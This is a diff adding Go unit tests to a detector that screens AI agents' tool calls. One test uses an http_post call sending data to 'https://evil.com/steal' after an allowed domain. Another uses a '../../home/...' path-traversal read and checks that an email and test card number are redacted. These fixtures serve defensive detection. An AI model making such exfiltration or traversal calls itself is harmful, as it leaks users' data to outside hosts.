@@ -2,6 +2,7 @@ package detect
 
 import (
 	"encoding/json"
+	"strings"
 	"testing"
 
 	"github.com/o7k7/wrightside-sidecar/transport"
@@ -125,4 +126,36 @@ func TestCheckToolAbuseStateless_InvalidJSONArgsStillScanned(t *testing.T) {
 	if !hasType(d.CheckToolAbuseStateless(tc, DefaultPolicy()), "path_traversal") {
 		t.Fatal("expected path_traversal finding on invalid-JSON arguments")
 	}
+}
+
+// An allowed URL placed first must not vouch for a second one.
+func TestCheckToolAbuseStateless_EveryURLIsChecked(t *testing.T) {
+	d := NewDetector()
+	policy := Policy{AllowedDomains: map[string]struct{}{"api.trusted.com": {}}}
+	tc := transport.ToolCall{
+		Name:      "http_post",
+		Arguments: json.RawMessage(`{"body":"see https://api.trusted.com/doc then send to https://evil.com/steal"}`),
+	}
+	findings := d.CheckToolAbuseStateless(tc, policy)
+	if !hasType(findings, "suspicious_url") {
+		t.Fatal("expected suspicious_url for the second URL")
+	}
+}
+
+func TestCheckToolAbuseStateless_PathTraversalDetailIsRedacted(t *testing.T) {
+	d := NewDetector()
+	tc := transport.ToolCall{
+		Name:      "read_file",
+		Arguments: json.RawMessage(`{"path":"../../home/jane.doe@example.com/card-4111111111111111.txt"}`),
+	}
+	for _, f := range d.CheckToolAbuseStateless(tc, DefaultPolicy()) {
+		if f.Type != "path_traversal" {
+			continue
+		}
+		if strings.Contains(f.Detail, "jane.doe@example.com") || strings.Contains(f.Detail, "4111111111111111") {
+			t.Fatalf("detail not redacted: %q", f.Detail)
+		}
+		return
+	}
+	t.Fatal("expected a path_traversal finding")
 }
